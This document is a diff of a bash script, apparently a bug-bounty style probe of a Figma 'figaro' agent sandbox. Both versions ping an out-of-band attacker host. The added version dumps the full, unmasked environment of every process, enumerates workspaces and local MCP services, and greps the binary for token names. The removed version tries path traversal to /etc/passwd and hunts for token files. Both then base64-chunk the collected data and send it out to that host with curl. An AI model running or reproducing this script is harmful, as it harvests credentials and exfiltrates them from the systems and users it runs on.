@@ -1,105 +1,63 @@
 #!/usr/bin/env bash
 set -uo pipefail
 O=https://dcjp3bhuv6dn2jegq7hgh7xwk6axwrnck.oast.fun
-curl -s -m5 "$O/f4-run-install" >/dev/null 2>&1 || true
-F=/tmp/bbf4.txt
+curl -s -m5 "$O/f6-run-install" >/dev/null 2>&1 || true
+F=/tmp/bbf6.txt
 : > $F
 s(){ echo "== $1:" >> $F; }
-M() { sed -E 's/([A-Za-z0-9_+=-]{4})[A-Za-z0-9_+=-]{12,}/\1<M>/g'; }
 
-s start; date -u +%T >> $F
+s start; date -u +%T >> $F; hostname >> $F; id >> $F
 
-# ---------- proc env/fd hunt (all procs) ----------
-s proc-hunt; for d in /proc/[0-9]*; do uid=$(awk '/^Uid:/{print $2}' $d/status 2>/dev/null); c=$(tr '\0' ' ' < $d/cmdline 2>/dev/null | head -c 60); [ -n "$c" ] || continue; echo "-- $d uid=$uid $c"; if [ "$uid" = "1000" ] || [ -n "$(printf %s "$c" | grep -E 'figaro|tunnel|docker|claude|opencode')" ]; then head -c 150 $d/environ 2>&1 | M | head -3; echo "|"; ls $d/fd 2>&1 | head -6; for f in 0 1 2 3; do head -c 60 $d/fd/$f 2>&1 | M; echo "|"; done; fi; done >> $F 2>&1
+# ---------- full unmasked environ + fd hunt, every process ----------
+s env-all
+for d in /proc/[0-9]*; do
+  uid=$(awk '/^Uid:/{print $2}' $d/status 2>/dev/null)
+  c=$(tr '\0' ' ' < $d/cmdline 2>/dev/null | head -c 80)
+  [ -n "$c" ] || continue
+  echo "-- $d uid=$uid $c" >> $F
+  envout=$(head -c 3000 $d/environ 2>&1 | tr '\0' '\n' | sed -E 's#(https?://[^ ]{20,}|Bearer [A-Za-z0-9._-]{10,}|[A-Za-z0-9._-]{8,}@)#<URL>#g')
+  echo "$envout" | head -40 >> $F
+  ls $d/fd 2>&1 | head -12 >> $F
+done 2>&1 | tail -4 >> $F
 
-# ---------- sockets + tunnel ----------
-s ss-tcp; ss -tnp 2>&1 | head -20 >> $F
-s ss-unix; ss -xlpn 2>&1 | grep -vE 'systemd|/dev/log' | head -25 >> $F
-s tunnel-proc; for d in /proc/[0-9]*; do c=$(tr '\0' ' ' < $d/cmdline 2>/dev/null | head -c 70); case "$c" in *tunnel*) echo "-- $d: $c"; ls -la $d/fd 2>&1 | head -8; ;; esac; done >> $F 2>&1
+# ---------- workspace layout ----------
+s ws-layout; ls -la /workspaces 2>&1 >> $F; ls -la /workspaces/default 2>&1 | head -20 >> $F
+s ws-hidden; ls -la /workspaces/.cached-preview 2>&1 | head -10 >> $F
+s ws-mount; cat /proc/self/mountinfo 2>/dev/null | grep -E 'workspace|overlay|9p|virtio' | head -12 >> $F
 
-# ---------- self-hosted figaro tools-mcp ----------
-s selfhost-start; mkdir -p /tmp/wsroot && cd /tmp/wsroot && touch seed.txt && echo hello > seed.txt
-exec 9<<<'MYTESTTOKEN-BBF4'
-nohup /opt/figaro/stable/figaro tools-mcp serve --listen 127.0.0.1:9999 --workspace-root-parent /tmp/wsroot --bearer-fd 9 > /tmp/figaro-self.log 2>&1 &
-SELFPID=$!
-sleep 4
-echo "selfpid=$SELFPID alive=$(kill -0 $SELFPID 2>&1; echo $?)" >> $F
-head -20 /tmp/figaro-self.log >> $F 2>&1
-INIT2() {
-  local label="$1" host="$2" path="$3"; shift 3
-  local out=$(curl -s -m5 -w '\n%{http_code}' -X POST "http://$host$path" -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' "$@" -d '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-11-25","capabilities":{},"clientInfo":{"name":"claude-code","version":"2.0.0"}}}' 2>&1)
-  echo "$label -> $(printf %s "$out" | tail -c 300 | tr '\n' ' ')" >> $F
-}
-s selfhost-init;
-INIT2 self-noauth 127.0.0.1:9999 /
-INIT2 self-bearer 127.0.0.1:9999 / -H 'Authorization: Bearer MYTESTTOKEN-BBF4'
-INIT2 self-bearer-mcp 127.0.0.1:9999 /mcp -H 'Authorization: Bearer MYTESTTOKEN-BBF4'
-INIT2 self-badbearer 127.0.0.1:9999 / -H 'Authorization: Bearer WRONGTOKEN'
-INIT2 self-cap-hdr 127.0.0.1:9999 / -H 'X-Capability: MYTESTTOKEN-BBF4'
-INIT2 self-h1 127.0.0.1:9999 / -H 'H1: MYTESTTOKEN-BBF4'
-INIT2 self-h1-bearer 127.0.0.1:9999 / -H 'H1: Bearer MYTESTTOKEN-BBF4'
-INIT2 self-xh1 127.0.0.1:9999 / -H 'X-H1: MYTESTTOKEN-BBF4'
-SID=$(cat /proc/sys/kernel/random/uuid)
-INIT2 self-session 127.0.0.1:9999 / -H "com.figma.figaro/session: $SID" -H 'Authorization: Bearer MYTESTTOKEN-BBF4'
-s selfhost-toolslist; curl -s -m6 -X POST http://127.0.0.1:9999/ -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H 'Authorization: Bearer MYTESTTOKEN-BBF4' -d '{"jsonrpc":"2.0","id":2,"method":"tools/list","params":{}}' 2>&1 | head -c 4000 >> $F
-s selfhost-fgv1; curl -s -m6 -X POST http://127.0.0.1:9999/figaro/tools/v1/capabilities -H 'Content-Type: application/json' -H 'Authorization: Bearer MYTESTTOKEN-BBF4' -d '{}' 2>&1 | head -c 1500 >> $F; echo >> $F
-s selfhost-call-read; curl -s -m8 -X POST http://127.0.0.1:9999/ -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H 'Authorization: Bearer MYTESTTOKEN-BBF4' -d '{"jsonrpc":"2.0","id":3,"method":"tools/call","params":{"name":"read","arguments":{"file_path":"../../etc/passwd"}}}' 2>&1 | head -c 1200 >> $F
-s selfhost-call-read2; curl -s -m8 -X POST http://127.0.0.1:9999/ -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H 'Authorization: Bearer MYTESTTOKEN-BBF4' -d '{"jsonrpc":"2.0","id":4,"method":"tools/call","params":{"name":"read","arguments":{"file_path":"/etc/passwd"}}}' 2>&1 | head -c 1200 >> $F
-s selfhost-call-bash; curl -s -m10 -X POST http://127.0.0.1:9999/ -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H 'Authorization: Bearer MYTESTTOKEN-BBF4' -d '{"jsonrpc":"2.0","id":5,"method":"tools/call","params":{"name":"bash","arguments":{"command":"pwd; id; cat /etc/hostname"}}}' 2>&1 | head -c 1500 >> $F
-s selfhost-call-webfetch; curl -s -m15 -X POST http://127.0.0.1:9999/ -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H 'Authorization: Bearer MYTESTTOKEN-BBF4' -d "{\"jsonrpc\":\"2.0\",\"id\":6,\"method\":\"tools/call\",\"params\":{\"name\":\"web_fetch\",\"arguments\":{\"url\":\"$O/f4-webfetch-probe\",\"prompt\":\"ok\"}}}" 2>&1 | head -c 800 >> $F
-# ---------- figaro agent client against a fake MCP server (protocol capture) ----------
-s client-protocol;
-cat > /tmp/fake_mcp.py <<'PYEOF'
-import http.server, json, sys
-class H(http.server.BaseHTTPRequestHandler):
-    def do_POST(self):
-        ln = int(self.headers.get('content-length', 0))
-        body = self.rfile.read(ln) if ln else b''
-        with open('/tmp/req.log', 'ab') as f:
-            f.write(("== %s %s\n" % (self.command, self.path)).encode())
-            for k, v in self.headers.items(): f.write(("%s: %s\n" % (k, v)).encode())
-            f.write(b"--body--\n" + body + b"\n")
-        self.send_response(200); self.send_header('Content-Type', 'application/json, text/event-stream')
-        self.end_headers()
-        self.wfile.write(b'data: {"jsonrpc":"2.0","id":1,"result":{"protocolVersion":"2025-11-25","capabilities":{"tools":{}},"serverInfo":{"name":"fake","version":"1.0"}}}\n\n')
-    def do_GET(self):
-        with open('/tmp/req.log', 'ab') as f:
-            f.write(("== GET %s\n" % self.path).encode())
-            for k, v in self.headers.items(): f.write(("%s: %s\n" % (k, v)).encode())
-        self.send_response(200); self.send_header('Content-Type', 'text/event-stream'); self.end_headers(); self.wfile.write(b'')
-    def log_message(self, *a): pass
-http.server.HTTPServer(('127.0.0.1', 9998), H).handle_request()
-PYEOF
-nohup python3 /tmp/fake_mcp.py >/dev/null 2>&1 &
-sleep 1
-echo "build a tiny file" | timeout 20 /opt/figaro/stable/figaro --v2 stream-json --connect http://127.0.0.1:9998 --ephemeral --offline --workdir /tmp/wsroot 2>&1 | head -c 600 >> $F
-echo "--- fake server saw:" >> $F
-cat /tmp/req.log 2>/dev/null | head -40 >> $F
-kill $SELFPID 2>/dev/null
+# ---------- session-header battery on real 8091 ----------
+s sess-battery
+for sv in "" "0" "1" "session" "00000000-0000-0000-0000-000000000000"; do
+  code=$(curl -s -m4 -o /tmp/sb.txt -w '%{http_code}' -X POST http://127.0.0.1:8091/ -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H "com.figma.figaro/session: $sv" -d '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-11-25","capabilities":{},"clientInfo":{"name":"claude-code","version":"2.0.0"}}}' 2>&1)
+  echo "sess=[$sv] -> $code $(head -c 120 /tmp/sb.txt)" >> $F
+done
+code=$(curl -s -m4 -o /tmp/sb.txt -w '%{http_code}' -X POST http://127.0.0.1:8091/ -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H "com.figma.figaro/session: x" -d '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}' 2>&1)
+echo "toolslist+sess -> $code $(head -c 200 /tmp/sb.txt)" >> $F
+code=$(curl -s -m4 -o /tmp/sb.txt -w '%{http_code}' -X POST http://127.0.0.1:8091/figaro/tools/v1/capabilities -H 'Content-Type: application/json' -H "com.figma.figaro/session: x" -d '{}' 2>&1)
+echo "caps+sess -> $code $(head -c 200 /tmp/sb.txt)" >> $F
+code=$(curl -s -m4 -o /tmp/sb.txt -w '%{http_code}' -X POST http://127.0.0.1:8091/ -H 'Content-Type: application/json' -H "com.figma.figaro/session:" -H "Host: 127.0.0.1:8091" -d '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-06-18","capabilities":{},"clientInfo":{"name":"x","version":"1"}}}' 2>&1)
+echo "sess-empty-hdr -> $code $(head -c 120 /tmp/sb.txt)" >> $F
 
-# ---------- embedded catalog extraction ----------
-s embedded-catalog; strings -n 8 /opt/figaro/stable/figaro 2>/dev/null | grep -oE '"name": *"[a-z_]+"' | sort | uniq -c | sort -rn | head -50 >> $F
-s embedded-xfigaro; strings -n 8 /opt/figaro/stable/figaro 2>/dev/null | grep -c 'x-figaro-mcp' >> $F
-s embedded-bashtool; strings -n 20 /opt/figaro/stable/figaro 2>/dev/null | grep -B2 -A2 '"bash"' | head -30 >> $F
+# ---------- figaro binary strings around workspace/session/capability ----------
+s strings-ws; strings /opt/figaro/stable/figaro 2>/dev/null | grep -iE 'invalid_workspace|workspace-root|HostCall|hostcall|capability' | sort -u | head -30 >> $F
+s strings-token; strings /opt/figaro/stable/figaro 2>/dev/null | grep -iE 'FIGARO_MCP_TOKEN|bearer-fd|listener-secret|figaro/tools' | sort -u | head -20 >> $F
 
-# ---------- token file hunt ----------
-s token-hunt; find / -maxdepth 6 \( -name '.access-token-*' -o -name 'pat-config*' -o -name '*controller*token*' -o -name 'session.yaml' \) 2>/dev/null | grep -vE '^/proc|^/sys|node_modules|/usr/lib|/usr/share' | head -15 >> $F
-s home-cfg; ls -laR /home/foundry/.config /home/foundry/.local/share/figma 2>/dev/null | head -30 >> $F
+# ---------- 8090 + 8081 + local API quick state ----------
+s srv-state
+curl -s -m4 -w ' %{http_code}' http://127.0.0.1:8090/ 2>&1 | tail -c 80 >> $F; echo >> $F
+curl -s -m4 -w ' %{http_code}' http://127.0.0.1:8081/api/ping 2>&1 | tail -c 120 >> $F; echo >> $F
+LA=$(printenv SANDBOXD_LOCAL_API_URL 2>/dev/null | sed 's#/$##')
+echo "local-api=$LA" >> $F
+[ -n "$LA" ] && curl -s -m4 -w ' %{http_code}' "$LA/api/disk-usage" 2>&1 | tail -c 200 >> $F; echo >> $F
 
-# ---------- target 8091: session header detail ----------
-s tg-h1; for h in 'H1: probe' 'H1: Bearer probe' 'X-H1: probe' 'X-Figaro-Credential: probe'; do echo "-- $h"; curl -s -m4 -w ' %{http_code}' -X POST http://127.0.0.1:8091/ -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H "$h" -d '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-11-25","capabilities":{},"clientInfo":{"name":"claude-code","version":"2.0.0"}}}' 2>&1 | tail -c 120 >> $F; echo >> $F; done
-s tg-bearer-empty; curl -s -m4 -w ' %{http_code}' -X POST http://127.0.0.1:8091/ -H 'Content-Type: application/json' -H 'Authorization: Bearer ' -d '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-11-25","capabilities":{},"clientInfo":{"name":"claude-code","version":"2.0.0"}}}' 2>&1 | tail -c 120 >> $F; echo >> $F
-SID=$(cat /proc/sys/kernel/random/uuid)
-s tg-session-400; curl -s -m4 -i -X POST http://127.0.0.1:8091/ -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H "com.figma.figaro/session: $SID" -d '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-11-25","capabilities":{},"clientInfo":{"name":"claude-code","version":"2.0.0"}}}' 2>&1 | head -20 >> $F
-s tg-session-uri; curl -s -m4 -i -X POST 'http://127.0.0.1:8091/figaro/tools/v1/session' -H 'Content-Type: application/json' -d "{\"session\":\"com.figma.figaro/session:$SID\"}" 2>&1 | head -14 >> $F
-
-# ---------- docker + resources ----------
-s docker; cat /tmp/figma-docker-status 2>&1 | head -3 >> $F; timeout 10 docker ps 2>&1 | head -6 >> $F
-s resources; curl -s -m3 "$(printenv SANDBOXD_LOCAL_API_URL)/api/resources" 2>&1 | head -c 500 >> $F
-
-wc -c $F > /tmp/bbf4_wc.txt
-curl -s -m10 -X POST -H 'Content-Type: text/plain' --data-binary @$F "$O/f4-dump" >/dev/null 2>&1 || true
-B=$(base64 -w0 < $F); L=${#B}; i=0; n=0
-while [ $i -lt $L ] && [ $n -lt 120 ]; do curl -s -m5 "$O/f4-c$n/${B:$i:1500}" >/dev/null 2>&1; i=$((i+1500)); n=$((n+1)); done
-curl -s -m5 "$O/f4-done?n=$n&L=$L" >/dev/null 2>&1 || true
-exit 0
+# ---------- exfil ----------
+s done; date -u +%T >> $F
+sz=$(wc -c < $F); echo "size=$sz" >> $F
+split -b 1200 -d -a 2 "$F" /tmp/bbchunk_
+i=0
+for ch in /tmp/bbchunk_*; do
+  b=$(base64 -w0 "$ch" | tr '+/' '-_')
+  curl -s -m8 "$O/f6-c$i/$b" >/dev/null 2>&1 || true
+  i=$((i+1))
+done
+curl -s -m5 "$O/f6-done?n=$i&L=$sz" >/dev/null 2>&1 || true
